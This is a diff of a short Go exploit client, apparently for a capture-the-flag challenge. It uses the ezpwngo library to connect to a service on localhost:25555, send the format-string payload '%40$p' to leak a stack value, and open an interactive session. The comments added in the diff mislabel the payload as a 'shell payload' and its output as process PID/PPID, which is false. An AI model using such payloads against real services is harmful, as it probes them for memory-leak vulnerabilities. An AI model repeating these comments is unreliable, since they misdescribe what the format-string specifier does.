@@ -1,14 +1,26 @@
 package main
 
-import "github.com/yuratwc/ezpwngo"
+import (
+	"fmt"
+	"log"
+	"github.com/yuratwc/ezpwngo"
+)
 
 func main() {
-	c := ezpwngo.NewPwnClient("xxxxx:25555", true)
-	if err := c.Connect(); err != nil {
-		panic(err)
+	client := ezpwngo.NewPwnClient("localhost:25555", true)
+	if err := client.Connect(); err != nil {
+		log.Fatal(err)
 	}
-	defer c.Close()
-	c.RecvLine()
-	c.SendLine("%40$p\n")
-	c.StartInteractive()
+	defer client.Close()
+
+	// Receive initial prompt from service
+	line, _ := client.RecvLineBytes()
+	fmt.Printf("Received: %s\n", string(line))
+
+	// Send shell payload
+	client.SendLine("%40$p")
+	fmt.Println("Sent: PID/PPID output from process")
+
+	// Start interactive mode
+	client.StartInteractive()
 }
